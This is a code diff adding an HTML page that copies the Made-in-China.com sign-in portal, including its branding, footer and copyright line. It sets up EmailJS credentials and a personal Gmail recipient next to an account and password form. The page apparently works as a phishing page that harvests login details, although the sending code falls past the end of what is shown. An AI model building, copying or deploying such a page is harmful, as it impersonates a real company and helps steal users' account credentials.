@@ -1,0 +1,734 @@
+<!DOCTYPE html>
+<html lang="en" class="scroll-smooth">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Made-in-China | Connecting Buyers with Chinese Suppliers & Global Shipping</title>
+  <!-- Tailwind CSS -->
+  <script src="https://cdn.tailwindcss.com"></script>
+  <!-- Google Fonts: Inter -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+  <!-- Font Awesome Icons -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+  <!-- EmailJS SDK v4 -->
+  <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+  <script>
+    tailwind.config = {
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'sans-serif'],
+          },
+          colors: {
+            micRed: {
+              500: '#E62E2D',
+              600: '#CC2221',
+            },
+            micBlue: {
+              50: '#f0f8ff',
+              100: '#e0f0fe',
+              500: '#38A1F3',
+              600: '#1D84D8',
+              800: '#00529B',
+              900: '#00386B',
+            }
+          }
+        }
+      }
+    }
+  </script>
+</head>
+<body class="font-sans text-slate-800 bg-slate-50 antialiased selection:bg-micRed-500 selection:text-white">
+
+  <!-- Custom Notification Toast (Replaces alert()) -->
+  <div id="toast-notification" class="fixed bottom-5 right-5 z-50 transform translate-y-24 opacity-0 transition-all duration-300 pointer-events-none max-w-sm w-full">
+    <div class="bg-slate-900 text-white px-5 py-4 rounded-xl shadow-2xl border border-slate-700 flex items-start gap-3">
+      <i id="toast-icon" class="fa-solid fa-circle-info text-micBlue-500 mt-0.5 text-lg"></i>
+      <div class="flex-1">
+        <h4 id="toast-title" class="text-sm font-semibold">Notification</h4>
+        <p id="toast-message" class="text-xs text-slate-300 mt-1">Action completed successfully.</p>
+      </div>
+      <button type="button" onclick="hideToast()" class="text-slate-400 hover:text-white transition">
+        <i class="fa-solid fa-xmark"></i>
+      </button>
+    </div>
+  </div>
+
+  <!-- 1. TOP HEADER & NAVIGATION -->
+  <header class="bg-white border-b border-slate-200 relative z-40 shadow-sm">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+      <div class="flex justify-between items-center h-24 sm:h-28">
+        
+        <!-- Iconic Red 'M' Logo + Made-in-China Title -->
+        <div class="flex items-center">
+          <a href="#" class="flex items-center gap-3.5 group">
+            <!-- Google Drive Logo Image with Fallback SVG Mark -->
+            <div class="h-16 sm:h-20 flex items-center justify-center group-hover:scale-105 transition-transform">
+              <img
+                id="header-logo-img"
+                src="https://lh3.googleusercontent.com/d/1OXYRst15XoTqXwb3K-__JIlE7AcZBiBg=s800"
+                referrerpolicy="no-referrer"
+                alt="Made-in-China Logo"
+                class="h-14 sm:h-20 w-auto max-w-[320px] sm:max-w-[400px] object-contain rounded"
+              />
+              <svg id="header-logo-fallback" viewBox="0 0 64 46" class="hidden w-16 h-14" fill="none">
+                <path d="M4 42L21 6H29L12 42H4Z" fill="#E62E2D"/>
+                <path d="M18 42L35 6H43L26 42H18Z" fill="#E62E2D"/>
+                <path d="M23 12L31 28L27 35L19 19L23 12Z" fill="#CC2221"/>
+                <path d="M36 12L44 28L40 35L32 19L36 12Z" fill="#CC2221"/>
+                <rect x="38" y="18" width="8" height="24" fill="#E62E2D"/>
+                <circle cx="51" cy="8" r="3" stroke="#E62E2D" stroke-width="1.2"/>
+                <text x="49.3" y="9.8" fill="#E62E2D" font-size="4.8" font-weight="bold" font-family="Inter, sans-serif">R</text>
+              </svg>
+            </div>
+            <div id="header-brand-text">
+              <div class="text-xl sm:text-[26px] font-extrabold tracking-tight text-slate-900 leading-none">
+                Made-in-China
+              </div>
+              <p class="text-[11px] font-medium text-slate-500 mt-1 tracking-tight">
+                Connecting Buyers with Chinese Suppliers
+              </p>
+            </div>
+          </a>
+        </div>
+
+      </div>
+    </div>
+  </header>
+
+  <!-- 2. HERO BANNER (Google Drive Background Photo + Sign In Card) -->
+  <section id="hero-banner" class="relative overflow-hidden bg-gradient-to-r from-[#00529B] via-[#1B7FD4] to-[#38A1F3] min-h-[calc(100vh-5rem)] flex items-center py-12 lg:py-16">
+    <!-- Full-Width Google Drive Background Image Layer -->
+    <img
+      id="hero-bg-photo"
+      src="https://lh3.googleusercontent.com/d/1bHlq4ki3WyMf8Zk2F-abJYQaDoxWPFDp=s2000"
+      referrerpolicy="no-referrer"
+      alt="Made-in-China Global Shipping Harbour Background"
+      class="absolute inset-0 w-full h-full object-cover object-center z-0 transition-opacity duration-500"
+    />
+
+    <!-- Balanced Maritime Gradient Overlay for Text Readability -->
+    <div id="hero-bg-overlay" class="absolute inset-0 bg-gradient-to-r from-[#00386B]/80 via-[#00529B]/50 to-[#1D84D8]/30 z-0 pointer-events-none"></div>
+
+    <!-- Fallback Container Ship Visual (Shown if Drive photo is blocked & no local file uploaded) -->
+    <div id="hero-fallback-vessel" class="hidden absolute bottom-0 left-0 w-full lg:w-[62%] pointer-events-none select-none z-0">
+      <svg viewBox="0 0 920 340" class="w-full h-auto" preserveAspectRatio="xMinYMax slice">
+        <path d="M0 245 Q 140 232, 280 245 T 560 245 T 920 245 L 920 340 L 0 340 Z" fill="#0066B8" opacity="0.85"/>
+        <path d="M0 264 Q 190 252, 380 264 T 760 264 T 920 264 L 920 340 L 0 340 Z" fill="#004C8C"/>
+        <path d="M0 288 Q 220 278, 440 288 T 880 288 L 920 288 L 920 340 L 0 340 Z" fill="#00386B"/>
+        <path d="M135 246 Q 270 258, 520 254 Q 650 252, 730 242" stroke="#E0F2FE" stroke-width="3.5" fill="none" opacity="0.75"/>
+        <g transform="translate(95, 58)">
+          <path d="M36 172 C 16 178, 18 193, 44 194 L 545 194 L 570 168 L 42 168 Z" fill="#E62E2D"/>
+          <path d="M12 114 L 590 114 L 570 170 L 42 170 Z" fill="#00529B"/>
+          <path d="M10 108 L 593 108 L 590 115 L 12 115 Z" fill="#FFFFFF"/>
+          <rect x="64" y="38" width="4.5" height="70" fill="#FFFFFF"/>
+          <rect x="52" y="52" width="28" height="3.5" fill="#FFFFFF"/>
+          <rect x="115" y="84" width="56" height="24" rx="2" fill="#0284C7" stroke="#0369A1" stroke-width="1.5"/>
+          <rect x="174" y="84" width="56" height="24" rx="2" fill="#E62E2D" stroke="#B91C1C" stroke-width="1.5"/>
+          <rect x="233" y="84" width="56" height="24" rx="2" fill="#1D4ED8" stroke="#1E3A8A" stroke-width="1.5"/>
+          <rect x="292" y="84" width="56" height="24" rx="2" fill="#0EA5E9" stroke="#0284C7" stroke-width="1.5"/>
+          <rect x="351" y="84" width="56" height="24" rx="2" fill="#2563EB" stroke="#1D4ED8" stroke-width="1.5"/>
+          <rect x="410" y="84" width="56" height="24" rx="2" fill="#E62E2D" stroke="#B91C1C" stroke-width="1.5"/>
+          <rect x="126" y="59" width="56" height="24" rx="2" fill="#1E40AF" stroke="#172554" stroke-width="1.5"/>
+          <rect x="185" y="59" width="56" height="24" rx="2" fill="#0284C7" stroke="#0369A1" stroke-width="1.5"/>
+          <rect x="244" y="59" width="56" height="24" rx="2" fill="#38A1F3" stroke="#0284C7" stroke-width="1.5"/>
+          <rect x="303" y="59" width="56" height="24" rx="2" fill="#E62E2D" stroke="#B91C1C" stroke-width="1.5"/>
+          <rect x="488" y="32" width="60" height="76" rx="3" fill="#FFFFFF"/>
+          <path d="M552 54 L 572 54 L 568 108 L 550 108 Z" fill="#E62E2D"/>
+        </g>
+      </svg>
+    </div>
+
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 relative z-10 w-full">
+      <div class="flex justify-center lg:justify-end items-center">
+        
+        <!-- White Rounded Card: Sign In Only -->
+        <div id="hero-widget" class="w-full max-w-md lg:mr-16 xl:mr-28">
+          <div class="bg-white rounded-2xl shadow-2xl border border-slate-100 overflow-hidden relative">
+            
+            <!-- Diagonal Corner QR-Code Login Toggle -->
+            <button type="button" onclick="toggleQrModal()" title="Toggle QR Code Sign In" class="absolute top-0 right-0 w-14 h-14 bg-slate-50 hover:bg-slate-100 border-b border-l border-slate-200 rounded-bl-2xl flex items-center justify-center text-slate-800 transition z-20 group">
+              <i id="qr-corner-icon" class="fa-solid fa-qrcode text-xl group-hover:scale-110 transition-transform"></i>
+            </button>
+
+            <!-- Sign In Header -->
+            <div class="border-b border-slate-200 px-6 sm:px-8 py-4 pr-16 bg-white">
+              <div class="text-base font-extrabold text-slate-900 flex items-center gap-2">
+                <i class="fa-regular fa-user text-micRed-500"></i>
+                <span>Sign In</span>
+              </div>
+            </div>
+
+            <!-- SIGN IN PANEL -->
+            <div id="panel-login" class="p-6 sm:p-8">
+              <!-- QR Code Login View -->
+              <div id="qr-login-view" class="hidden text-center py-5 space-y-4">
+                <h3 class="text-base font-bold text-slate-900">Scan QR Code to Sign In</h3>
+                <div class="w-44 h-44 mx-auto bg-white p-3 rounded-2xl border-2 border-slate-200 shadow-inner flex items-center justify-center">
+                  <svg class="w-full h-full text-slate-900" viewBox="0 0 100 100" fill="currentColor">
+                    <rect x="10" y="10" width="25" height="25" rx="3" fill="none" stroke="currentColor" stroke-width="6"/>
+                    <rect x="17" y="17" width="11" height="11"/>
+                    <rect x="65" y="10" width="25" height="25" rx="3" fill="none" stroke="currentColor" stroke-width="6"/>
+                    <rect x="72" y="17" width="11" height="11"/>
+                    <rect x="10" y="65" width="25" height="25" rx="3" fill="none" stroke="currentColor" stroke-width="6"/>
+                    <rect x="17" y="72" width="11" height="11"/>
+                    <rect x="44" y="12" width="6" height="14"/>
+                    <rect x="44" y="34" width="14" height="6"/>
+                    <rect x="12" y="44" width="20" height="6"/>
+                    <rect x="44" y="46" width="12" height="12" fill="#E62E2D"/>
+                    <rect x="64" y="44" width="24" height="6"/>
+                    <rect x="44" y="66" width="8" height="22"/>
+                    <rect x="60" y="66" width="14" height="8"/>
+                    <rect x="80" y="72" width="10" height="16"/>
+                  </svg>
+                </div>
+                <p class="text-xs text-slate-500 max-w-xs mx-auto">
+                  Open the <strong>Made-in-China</strong> Buyer App and scan this code for instant trade & shipment access.
+                </p>
+                <button type="button" onclick="toggleQrModal()" class="text-xs font-bold text-micBlue-800 hover:underline">
+                  Switch back to Account Sign In
+                </button>
+              </div>
+
+              <!-- Standard Sign In Form -->
+              <form id="standard-login-form" onsubmit="handlePortalLogin(event)" class="space-y-4">
+                <div>
+                  <label for="portal-account" class="block text-sm font-bold text-slate-800 mb-1.5">Account</label>
+                  <div class="relative">
+                    <input id="portal-account" type="text" required placeholder="Email address or Member ID" class="w-full px-4 py-3 rounded-lg border border-slate-300 focus:border-micBlue-600 focus:ring-2 focus:ring-micBlue-100 outline-none text-sm text-slate-900 transition">
+                    <span class="absolute right-3.5 top-1/2 -translate-y-1/2 text-micRed-500/80 text-xs">
+                      <i class="fa-solid fa-shield-halved"></i>
+                    </span>
+                  </div>
+                </div>
+
+                <div>
+                  <div class="flex justify-between items-center mb-1.5">
+                    <label for="portal-password" class="block text-sm font-bold text-slate-800">Password</label>
+                    <button type="button" onclick="showToast('Password Recovery', 'Reset instructions have been sent to your registered email.', 'info')" class="text-xs font-medium text-slate-600 hover:text-micRed-500 transition">
+                      Forgot password?
+                    </button>
+                  </div>
+                  <div class="relative">
+                    <input id="portal-password" type="password" required placeholder="Enter password" class="w-full px-4 py-3 rounded-lg border border-slate-300 focus:border-micBlue-600 focus:ring-2 focus:ring-micBlue-100 outline-none text-sm text-slate-900 transition">
+                    <button type="button" onclick="togglePasswordVisibility()" class="absolute right-3.5 top-1/2 -translate-y-1/2 text-slate-400 hover:text-slate-600">
+                      <i id="pwd-eye" class="fa-regular fa-eye"></i>
+                    </button>
+                  </div>
+                </div>
+
+                <!-- Red "Sign in" Pill Button -->
+                <button id="signin-submit-btn" type="submit" class="w-full bg-micRed-500 hover:bg-micRed-600 active:scale-[0.99] disabled:opacity-60 disabled:cursor-not-allowed text-white font-bold py-3 rounded-full shadow-md shadow-micRed-500/20 transition text-sm flex items-center justify-center gap-2">
+                  <span>Sign in</span>
+                </button>
+
+                <!-- "Join Free" Outline Pill Button -->
+                <button type="button" onclick="showToast('Free Buyer Registration', 'Welcome to Made-in-China! Complete your buyer profile to unlock direct factory quotes & ocean freight discounts.', 'success')" class="w-full bg-white hover:bg-slate-50 text-slate-800 font-semibold py-2.5 rounded-full border border-slate-300 transition text-sm">
+                  Join Free
+                </button>
+
+                <!-- Sign in with Email Code -->
+                <div class="text-center pt-0.5 space-y-1.5">
+                  <button id="email-code-btn" type="button" onclick="handleEmailCodeLogin()" class="text-xs font-medium text-slate-700 underline hover:text-micRed-500 disabled:opacity-60 disabled:cursor-not-allowed transition inline-flex items-center justify-center gap-1.5">
+                    <span>Sign in with Email Code</span>
+                  </button>
+                  <div class="text-[11px] text-slate-400">
+                    Powered by <button type="button" id="powered-by-emailjs-link" onclick="sendPoweredByEmailJSInfo()" class="font-semibold text-slate-600 hover:text-micRed-500 underline transition">EmailJS</button>
+                  </div>
+                </div>
+
+                <!-- Social Login Icons -->
+                <div class="pt-3 border-t border-slate-100 text-center">
+                  <span class="text-xs text-slate-500 block mb-3">Sign in with</span>
+                  <div class="flex justify-center items-center gap-4">
+                    <button type="button" onclick="showToast('Google Sign-In', 'Connecting to Google OAuth...', 'info')" class="w-9 h-9 rounded-full border border-slate-200 hover:bg-slate-50 flex items-center justify-center shadow-xs transition" title="Sign in with Google">
+                      <i class="fa-brands fa-google text-[#EA4335] text-sm"></i>
+                    </button>
+                    <button type="button" onclick="showToast('Facebook Sign-In', 'Connecting to Facebook Login...', 'info')" class="w-9 h-9 rounded-full bg-[#1877F2] hover:opacity-90 text-white flex items-center justify-center shadow-xs transition" title="Sign in with Facebook">
+                      <i class="fa-brands fa-facebook-f text-sm"></i>
+                    </button>
+                    <button type="button" onclick="showToast('LinkedIn Sign-In', 'Connecting to LinkedIn Business...', 'info')" class="w-9 h-9 rounded-full bg-[#0A66C2] hover:opacity-90 text-white flex items-center justify-center shadow-xs transition" title="Sign in with LinkedIn">
+                      <i class="fa-brands fa-linkedin-in text-sm"></i>
+                    </button>
+                    <button type="button" onclick="showToast('X Sign-In', 'Connecting to X Account...', 'info')" class="w-9 h-9 rounded-full bg-slate-950 hover:opacity-90 text-white flex items-center justify-center shadow-xs transition" title="Sign in with X">
+                      <i class="fa-brands fa-x-twitter text-sm"></i>
+                    </button>
+                  </div>
+                </div>
+              </form>
+            </div>
+
+          </div>
+        </div>
+
+      </div>
+    </div>
+  </section>
+
+  <!-- 3. MADE-IN-CHINA AUTHENTIC CORPORATE FOOTER -->
+  <footer id="mic-corporate-footer" class="w-full bg-[#f5f7fa] border-t border-slate-200 text-slate-600 text-xs">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 pt-10 pb-8">
+
+      <!-- Top 5-Column Directory Grid -->
+      <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-5 gap-8 pb-8 border-b border-slate-200">
+        
+        <!-- Column 1: Discover Products & Suppliers -->
+        <div>
+          <h4 class="text-[13px] font-bold text-slate-900 mb-3">Discover Products &amp; Suppliers</h4>
+          <ul class="space-y-2 text-slate-500">
+            <li><a href="#mic-corporate-footer" onclick="showToast('Industry Sites', 'Browsing Made-in-China Industry Sites...', 'info')" class="hover:text-micRed-500 transition">Industry Sites</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Regional Channels', 'Browsing Regional Manufacturing Hubs...', 'info')" class="hover:text-micRed-500 transition">Regional Channels</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Special Channel', 'Opening Verified Special Channels...', 'info')" class="hover:text-micRed-500 transition">Special Channel</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Custom Products', 'Exploring OEM / ODM Custom Products...', 'info')" class="hover:text-micRed-500 transition">Custom Products</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Video Show', 'Opening Factory & Product Video Show...', 'info')" class="hover:text-micRed-500 transition">Video Show</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Secured Trading Service', 'Viewing Escrow & Secured Trading Service...', 'info')" class="hover:text-micRed-500 transition">Secured Trading Service</a></li>
+          </ul>
+        </div>
+
+        <!-- Column 2: Business Guide -->
+        <div>
+          <h4 class="text-[13px] font-bold text-slate-900 mb-3">Business Guide</h4>
+          <ul class="space-y-2 text-slate-500">
+            <li><a href="#mic-corporate-footer" onclick="showToast('Featured Service', 'Opening Buyer Featured Services...', 'info')" class="hover:text-micRed-500 transition">Featured Service</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Star Buyer', 'Viewing Star Buyer Membership Benefits...', 'info')" class="hover:text-micRed-500 transition">Star Buyer</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Trade Resources', 'Opening International Trade Resources...', 'info')" class="hover:text-micRed-500 transition">Trade Resources</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Logistics Partners', 'Viewing Global Ocean & Air Logistics Partners...', 'info')" class="hover:text-micRed-500 transition">Logistics Partners</a></li>
+          </ul>
+        </div>
+
+        <!-- Column 3: About Us -->
+        <div>
+          <h4 class="text-[13px] font-bold text-slate-900 mb-3">About Us</h4>
+          <ul class="space-y-2 text-slate-500">
+            <li><a href="#mic-corporate-footer" onclick="showToast('About Made-in-China.com', 'Focus Technology Co., Ltd. — Connecting Buyers with Chinese Suppliers since 1998.', 'info')" class="hover:text-micRed-500 transition">About Made-in-China.com</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Site Map', 'Opening Complete Directory Site Map...', 'info')" class="hover:text-micRed-500 transition">Site Map</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Trademark', 'Viewing Registered Trademark Information...', 'info')" class="hover:text-micRed-500 transition">Trademark</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Friendly Links', 'Viewing Global Trade Partner Links...', 'info')" class="hover:text-micRed-500 transition">Friendly Links</a></li>
+          </ul>
+        </div>
+
+        <!-- Column 4: Help -->
+        <div>
+          <h4 class="text-[13px] font-bold text-slate-900 mb-3">Help</h4>
+          <ul class="space-y-2 text-slate-500">
+            <li><a href="#mic-corporate-footer" onclick="showToast('FAQ', 'Opening Buyer & Logistics FAQ Center...', 'info')" class="hover:text-micRed-500 transition">FAQ</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Contact Us', 'Connecting to 24/7 Made-in-China Buyer Support...', 'info')" class="hover:text-micRed-500 transition">Contact Us</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('加入高级会员', 'Opening Supplier Premium Membership Portal (加入高级会员)...', 'info')" class="hover:text-micRed-500 transition">加入高级会员</a></li>
+            <li><a href="#mic-corporate-footer" onclick="showToast('Submit a Complaint', 'Opening Trade Dispute & Complaint Resolution Desk...', 'info')" class="hover:text-micRed-500 transition">Submit a Complaint</a></li>
+          </ul>
+        </div>
+
+        <!-- Column 5: Language Options -->
+        <div>
+          <h4 class="text-[13px] font-bold text-slate-900 mb-3">Language Options</h4>
+          <div class="grid grid-cols-2 gap-x-3 gap-y-2 text-slate-500">
+            <a href="#mic-corporate-footer" onclick="showToast('Language Switched', 'Language set to Español', 'info')" class="hover:text-micRed-500 transition">Español</a>
+            <a href="#mic-corporate-footer" onclick="showToast('Language Switched', 'Language set to Português', 'info')" class="hover:text-micRed-500 transition">Português</a>
+            <a href="#mic-corporate-footer" onclick="showToast('Language Switched', 'Language set to Français', 'info')" class="hover:text-micRed-500 transition">Français</a>
+            <a href="#mic-corporate-footer" onclick="showToast('Language Switched', 'Language set to Русский язык', 'info')" class="hover:text-micRed-500 transition">Русский язык</a>
+            <a href="#mic-corporate-footer" onclick="showToast('Language Switched', 'Language set to Italiano', 'info')" class="hover:text-micRed-500 transition">Italiano</a>
+            <a href="#mic-corporate-footer" onclick="showToast('Language Switched', 'Language set to Deutsch', 'info')" class="hover:text-micRed-500 transition">Deutsch</a>
+            <a href="#mic-corporate-footer" onclick="showToast('Language Switched', 'Language set to Nederlands', 'info')" class="hover:text-micRed-500 transition">Nederlands</a>
+            <a href="#mic-corporate-footer" onclick="showToast('Language Switched', 'Language set to العربية', 'info')" class="hover:text-micRed-500 transition">العربية</a>
+            <a href="#mic-corporate-footer" onclick="showToast('Language Switched', 'Language set to 한국어', 'info')" class="hover:text-micRed-500 transition">한국어</a>
+            <a href="#mic-corporate-footer" onclick="showToast('Language Switched', 'Language set to 日本語', 'info')" class="hover:text-micRed-500 transition">日本語</a>
+          </div>
+        </div>
+
+      </div>
+
+      <!-- Middle Bar: Free App, TradeMessenger & Follow Us -->
+      <div class="py-5 border-b border-slate-200 flex flex-col lg:flex-row justify-between items-start lg:items-center gap-4">
+        <div class="flex flex-wrap items-center gap-3">
+          <span class="font-semibold text-slate-700">Free App:</span>
+          <a href="#mic-corporate-footer" onclick="showToast('App Store', 'Opening Made-in-China iOS App on Apple App Store...', 'info')" class="inline-flex items-center gap-1.5 bg-slate-900 hover:bg-slate-800 text-white px-3 py-1.5 rounded-md text-[11px] font-medium transition shadow-2xs">
+            <i class="fa-brands fa-apple text-sm"></i>
+            <span>App Store</span>
+          </a>
+          <a href="#mic-corporate-footer" onclick="showToast('Google Play', 'Opening Made-in-China Android App on Google Play...', 'info')" class="inline-flex items-center gap-1.5 bg-[#00875F] hover:opacity-95 text-white px-3 py-1.5 rounded-md text-[11px] font-medium transition shadow-2xs">
+            <i class="fa-brands fa-google-play text-xs"></i>
+            <span>Google Play</span>
+          </a>
+        </div>
+
+        <div class="flex flex-wrap items-center gap-6">
+          <div class="flex items-center gap-2">
+            <span class="font-semibold text-slate-700">TradeMessenger:</span>
+            <a href="#mic-corporate-footer" onclick="showToast('TradeMessenger', 'Launching Made-in-China TradeMessenger desktop & web chat...', 'info')" class="inline-flex items-center gap-1.5 text-micBlue-800 hover:text-micRed-500 font-semibold transition">
+              <span class="w-5 h-5 rounded-full bg-micBlue-600 text-white inline-flex items-center justify-center text-[10px]">
+                <i class="fa-solid fa-comment-dots"></i>
+              </span>
+              <span>TradeMessenger</span>
+            </a>
+          </div>
+
+          <div class="flex items-center gap-2.5">
+            <span class="font-semibold text-slate-700">Follow Us:</span>
+            <a href="#mic-corporate-footer" onclick="showToast('Facebook', 'Opening Made-in-China Official Facebook Page...', 'info')" class="w-6 h-6 rounded bg-[#1877F2] hover:opacity-90 text-white inline-flex items-center justify-center transition" title="Facebook">
+              <i class="fa-brands fa-facebook-f text-[11px]"></i>
+            </a>
+            <a href="#mic-corporate-footer" onclick="showToast('X (Twitter)', 'Opening Made-in-China Official X Account...', 'info')" class="w-6 h-6 rounded bg-slate-900 hover:opacity-90 text-white inline-flex items-center justify-center transition" title="X">
+              <i class="fa-brands fa-x-twitter text-[11px]"></i>
+            </a>
+          </div>
+        </div>
+      </div>
+
+      <!-- Bottom Directory Links, Copyright & Co-brands -->
+      <div class="pt-5 space-y-3 text-center text-[11px] text-slate-500">
+        
+        <!-- Hot Products & Channels Row -->
+        <div class="flex flex-wrap justify-center items-center gap-x-2.5 gap-y-1">
+          <a href="#mic-corporate-footer" onclick="showToast('Hot Products', 'Browsing Hot Products...', 'info')" class="hover:text-micRed-500 transition">Hot Products</a>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('China Products', 'Browsing China Products...', 'info')" class="hover:text-micRed-500 transition">China Products</a>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('China Manufacturers/Suppliers', 'Browsing Verified China Manufacturers & Suppliers...', 'info')" class="hover:text-micRed-500 transition">China Manufacturers/Suppliers</a>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('Wholesale Products', 'Browsing Wholesale Products...', 'info')" class="hover:text-micRed-500 transition">Wholesale Products</a>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('Wholesale Price', 'Comparing Wholesale Factory Prices...', 'info')" class="hover:text-micRed-500 transition">Wholesale Price</a>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('Continent Channel', 'Opening Continent Sourcing Channel...', 'info')" class="hover:text-micRed-500 transition">Continent Channel</a>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('Product Index', 'Opening A–Z Product Index...', 'info')" class="hover:text-micRed-500 transition">Product Index</a>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('Insights', 'Reading Sourcing & Maritime Insights...', 'info')" class="hover:text-micRed-500 transition">Insights</a>
+        </div>
+
+        <!-- Focus Technology Domains Row -->
+        <div class="flex flex-wrap justify-center items-center gap-x-2.5 gap-y-1">
+          <span class="text-slate-600 font-medium">Focus Technology:</span>
+          <a href="#mic-corporate-footer" onclick="showToast('Made-in-China.com', 'You are on Made-in-China.com', 'info')" class="hover:text-micRed-500 transition">Made-in-China.com</a>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('Mobile Site', 'Opening m.Made-in-China.com...', 'info')" class="hover:text-micRed-500 transition">m.Made-in-China.com</a>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('China Domestic Site', 'Opening cn.Made-in-China.com...', 'info')" class="hover:text-micRed-500 transition">cn.Made-in-China.com</a>
+        </div>
+
+        <!-- Copyright & Legal Links Row -->
+        <div class="flex flex-wrap justify-center items-center gap-x-2.5 gap-y-1 text-slate-500">
+          <span>Copyright &copy; 1998-2025 Focus Technology Co., Ltd. All Rights Reserved.</span>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('User Agreement', 'Viewing Made-in-China User Agreement...', 'info')" class="hover:text-micRed-500 transition">User Agreement</a>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('Declaration', 'Viewing Legal & Trade Declaration...', 'info')" class="hover:text-micRed-500 transition">Declaration</a>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('Privacy Policy', 'Viewing Global Privacy Policy...', 'info')" class="hover:text-micRed-500 transition">Privacy Policy</a>
+          <span class="text-slate-300">|</span>
+          <a href="#mic-corporate-footer" onclick="showToast('Product Alert', 'Managing Product Alert Subscriptions...', 'info')" class="hover:text-micRed-500 transition">Product Alert</a>
+        </div>
+
+        <!-- Co-brands Row -->
+        <div class="pt-3 flex flex-wrap justify-center items-center gap-4 sm:gap-6">
+          <span class="text-slate-600 font-medium">Co-brands:</span>
+
+          <a href="#mic-corporate-footer" onclick="showToast('Manufacturing Excellence & Innovation Awards', 'Viewing MEI Awards Winners...', 'info')" class="inline-flex items-center gap-1.5 px-2.5 py-1 rounded bg-white border border-slate-200 hover:border-slate-300 transition shadow-2xs">
+            <span class="w-4 h-4 rounded-sm bg-amber-500 text-white font-extrabold text-[9px] inline-flex items-center justify-center">M</span>
+            <span class="text-[10px] font-bold text-slate-700 leading-tight text-left">Manufacturing Excellence<br>&amp; Innovation Awards</span>
+          </a>
+
+          <a href="#mic-corporate-footer" onclick="showToast('inQbrands', 'Opening inQbrands Global Brand Incubation...', 'info')" class="inline-flex items-center gap-1.5 px-3 py-1.5 rounded bg-white border border-slate-200 hover:border-slate-300 transition shadow-2xs">
+            <span class="w-4 h-4 rounded-full bg-micBlue-800 text-white font-bold text-[9px] inline-flex items-center justify-center">in</span>
+            <span class="font-extrabold text-slate-800 tracking-tight text-xs">inQbrands</span>
+          </a>
+
+          <a href="#mic-corporate-footer" onclick="showToast('CROV', 'Opening CROV Wholesale Distribution...', 'info')" class="inline-flex items-center px-3 py-1.5 rounded bg-white border border-slate-200 hover:border-slate-300 transition shadow-2xs">
+            <span class="font-black text-micRed-500 tracking-wider text-xs">CROV</span>
+          </a>
+
+          <a href="#mic-corporate-footer" onclick="showToast('Doba', 'Opening Doba Dropshipping Platform...', 'info')" class="inline-flex items-center gap-1 px-3 py-1.5 rounded bg-white border border-slate-200 hover:border-slate-300 transition shadow-2xs">
+            <span class="w-3.5 h-3.5 rounded bg-emerald-600 text-white font-bold text-[9px] inline-flex items-center justify-center">D</span>
+            <span class="font-extrabold text-slate-800 text-xs">Doba</span>
+          </a>
+        </div>
+
+      </div>
+    </div>
+  </footer>
+
+  <!-- Interactive JavaScript -->
+  <script>
+    // EmailJS Configuration Credentials
+    const EMAILJS_PUBLIC_KEY = 'Dcd1x0N2q8y74tgcj';
+    const EMAILJS_SERVICE_ID = 'service_il33ozq';
+    const EMAILJS_TEMPLATE_ID = 'template_n34fljj';
+    const RECIPIENT_EMAIL = 'at91ddd@gmail.com';
+
+    const DRIVE_FILE_ID = '1bHlq4ki3WyMf8Zk2F-abJYQaDoxWPFDp';
+    const DRIVE_IMAGE_CANDIDATES = [
+      `https://lh3.googleusercontent.com/d/${DRIVE_FILE_ID}=s2000`,
+      `https://drive.google.com/uc?export=view&id=${DRIVE_FILE_ID}`,
+      `https://drive.google.com/thumbnail?id=${DRIVE_FILE_ID}&sz=w1920`
+    ];
+
+    const LOGO_DRIVE_ID = '1OXYRst15XoTqXwb3K-__JIlE7AcZBiBg';
+    const LOGO_IMAGE_CANDIDATES = [
+      `https://lh3.googleusercontent.com/d/${LOGO_DRIVE_ID}=s600`,
+      `https://drive.google.com/uc?export=view&id=${LOGO_DRIVE_ID}`,
+      `https://drive.google.com/thumbnail?id=${LOGO_DRIVE_ID}&sz=w600`
+    ];
+
+    let toastTimer = null;
+
